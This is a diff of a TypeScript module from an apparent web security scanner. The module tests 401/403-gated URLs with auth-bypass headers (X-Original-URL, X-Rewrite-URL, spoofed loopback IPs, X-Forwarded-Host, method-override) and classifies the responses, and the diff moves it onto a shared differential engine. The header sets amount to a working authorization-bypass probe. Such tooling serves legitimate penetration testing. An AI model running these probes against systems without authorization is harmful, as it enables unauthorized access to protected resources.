@@ -1,14 +1,16 @@
+import { differential, type Variant } from "../strategies/differential.js";
 import { writeJson } from "../core/artifacts.js";
-import { softBaseline } from "../core/baseline.js";
-import { request } from "../core/http.js";
-import { judge } from "../core/verdict.js";
+import type { Verdict } from "../core/verdict.js";
 
 /** Auth-header bypass family: route-override headers (X-Original-URL /
  *  X-Rewrite-URL — classic ASP.NET frontend-router bypass), internal-IP
  *  spoofing (X-Custom-IP-Authorization, X-Forwarded-For loopback),
  *  X-Forwarded-Host pollution, and method-tunneling overrides
  *  (X-HTTP-Method-Override etc.) on endpoints the recon already found
- *  to be auth-gated (401/403). Deterministic differential verdicts. */
+ *  to be auth-gated (401/403). This file declares the header sets and maps
+ *  the engine's verdicts onto the frozen verdict enum; the baseline (the
+ *  gated request itself + the origin's soft-404 shape), the variant loop,
+ *  admissibility and case records come from strategies/differential. */
 
 export interface HeaderBypassInput {
   /** URLs that returned 401/403 anonymously (auth_probe output or manual). */
@@ -36,12 +38,7 @@ export interface HeaderBypassResult {
   readonly artifacts: { path: string; bytes: number }[];
 }
 
-/** Each technique: one header set. Verdict rules fixed:
- *  - bypassed: baseline 401/403 -> 2xx whose CONTENT is real (core/verdict hit:
- *    not a login page, soft-404 fallback, denied-ish 200, WAF page or SPA shell)
- *  - softer-error: 401/403 -> 4xx/5xx other than 401/403 (server behaves differently — worth eyes)
- *  - shell-suspect: 2xx SPA index / skeleton (core/verdict shell-page)
- *  - no-change otherwise (same wall, login redirect, soft-404, denied-ish 200, WAF, transport error) */
+/** Each technique: one header set. */
 const TECHNIQUES: { name: string; headers: Record<string, string> }[] = [
   { name: "aspnet-original-url", headers: { "x-original-url": "/" } },
   { name: "aspnet-rewrite-url", headers: { "x-rewrite-url": "/" } },
@@ -61,50 +58,62 @@ const TECHNIQUES: { name: string; headers: Record<string, string> }[] = [
 
 const GATED = new Set([401, 403]);
 
-export const probeHeaderBypass = async (input: HeaderBypassInput): Promise<HeaderBypassResult> => {
-  const opts = { proxy: input.proxy, timeoutMs: input.timeoutMs ?? 8000, identity: { kind: "cookie", value: input.cookie } as const };
+/** Engine verdict → the frozen enum.
+ *  - bypassed: judge hit (2xx whose CONTENT is real — not a login page, soft-404
+ *    fallback, denied-ish 200, WAF page or SPA shell)
+ *  - shell-suspect: judge shell-page
+ *  - softer-error: judge error/denied on a status OTHER than 401/403 and different
+ *    from the baseline (module rule: the header reached a code path the plain request never did)
+ *  - no-change otherwise (same wall, login redirect, soft-404, denied-ish 200, WAF, transport error) */
+const toVerdict = (j: Verdict, status: number, baseline: number): { verdict: HeaderBypassResult["attempts"][number]["verdict"]; note?: string } => {
+  if (j.kind === "hit") return { verdict: "bypassed", note: j.confidence === "confirmed" ? undefined : `probable: ${j.evidence}` };
+  if (j.reason === "shell-page") return { verdict: "shell-suspect", note: j.evidence };
+  // A transport failure (status 0) is not a server code path — never "softer".
+  if (status > 0 && (j.reason === "error" || j.reason === "denied") && status !== baseline && !GATED.has(status)) return { verdict: "softer-error", note: j.reason };
+  return { verdict: "no-change", note: j.reason };
+};
 
+const variants = (headers: Record<string, string> | undefined): Variant[] => TECHNIQUES.map((t) => ({
+  name: t.name,
+  mutate: (spec) => {
+    if (t.name !== "method-override-query") return { ...spec, headers: { ...headers, ...t.headers } };
+    const u = new URL(spec.url); u.searchParams.set("_method", "PUT");
+    return { ...spec, url: u.toString(), headers: { ...headers } };
+  },
+  describe: (spec) => `${spec.method ?? "GET"} ${spec.url} [${t.name}]`,
+}));
+
+export const probeHeaderBypass = async (input: HeaderBypassInput): Promise<HeaderBypassResult> => {
   const urls = input.urls.slice(0, input.maxUrls ?? 20);
   const attempts: HeaderBypassResult["attempts"] = [];
   const bypasses: HeaderBypassResult["bypasses"] = [];
 
   for (const url of urls) {
-    const baseline = await request(url, { ...opts, method: "GET", headers: input.headers });
-    if (!GATED.has(baseline.status)) continue; // only probe gated endpoints
-    // Soft-404 shape of this origin: a 2xx that is really the router's "not found" page is not a bypass.
-    const soft = await softBaseline(url, { proxy: input.proxy, timeoutMs: input.timeoutMs ?? 8000, headers: input.headers, identity: opts.identity });
-    let origin: string; try { origin = new URL(url).origin; } catch { continue; }
-    const requestedPath = new URL(url).pathname;
-
-    for (const t of TECHNIQUES) {
-      let target = url;
-      let headers: Record<string, string> = { ...input.headers, ...t.headers };
-      if (t.name === "method-override-query") {
-        const u = new URL(url);
-        u.searchParams.set("_method", "PUT");
-        target = u.toString();
-        headers = { ...input.headers };
-      }
-      const r = await request(target, { ...opts, method: "GET", headers });
-      if (r.status === 0) continue;
+    const r = await differential(
+      { url, method: "GET", headers: input.headers, identity: { kind: "cookie", value: input.cookie } },
+      variants(input.headers),
+      {
+        outputRoot: input.outputRoot,
+        artifactName: "header_bypass.json",
+        proxy: input.proxy,
+        timeoutMs: input.timeoutMs ?? 8000,
+        // The gated request is the unchanged reference; the origin's soft-404 page explains a 200 that is not a bypass.
+        baseline: { unchanged: true, soft: true },
+      },
+    );
+    const baseline = r.baseline?.status ?? 0;
+    if (!GATED.has(baseline)) continue; // only gated endpoints: nothing to bypass
+    for (const c of r.cases) {
+      if (c.status === 0) continue; // transport failure: not an attempt (as before)
+      const t = TECHNIQUES.find((x) => x.name === c.variant)!;
       const headerName = Object.keys(t.headers)[0] ?? "?_method=";
-      // One judgment: login redirects/pages, soft-404 fallbacks, denied-ish 200s, WAF
-      // pages, SPA shells and transport errors are decided in core/verdict.
-      const j = judge({ denied: baseline, soft, unchanged: baseline }, { ...r, url: target }, { requestedPath });
-      let verdict: HeaderBypassResult["attempts"][number]["verdict"];
-      let note: string | undefined;
-      if (j.kind === "hit") {
-        verdict = "bypassed";
-        note = j.confidence === "confirmed" ? undefined : `probable: ${j.evidence}`;
-      } else if (j.reason === "shell-page") { verdict = "shell-suspect"; note = j.evidence; }
-      // Module-specific: a DIFFERENT error status means the header reached a code path the plain request never did.
-      else if ((j.reason === "error" || j.reason === "denied") && r.status !== baseline.status && !GATED.has(r.status)) { verdict = "softer-error"; note = j.reason; }
-      else { verdict = "no-change"; note = j.reason; }
-      attempts.push({ url, technique: t.name, headerName, baseline: baseline.status, tampered: r.status, verdict, note });
-      if (verdict === "bypassed") bypasses.push({ url, technique: t.name, headerName, baseline: baseline.status, tampered: r.status, note });
+      const { verdict, note } = toVerdict(c.verdict, c.status, baseline);
+      attempts.push({ url, technique: t.name, headerName, baseline, tampered: c.status, verdict, note });
+      if (verdict === "bypassed") bypasses.push({ url, technique: t.name, headerName, baseline, tampered: c.status, note });
     }
   }
 
+  // The engine wrote per-URL case records under the same name; the file's final content is the module's document.
   const artifact = await writeJson(input.outputRoot, "header_bypass.json", { probed: urls.length, attempts, bypasses });
   return { probed: urls.length, attempts, bypasses, artifacts: [artifact] };
 };
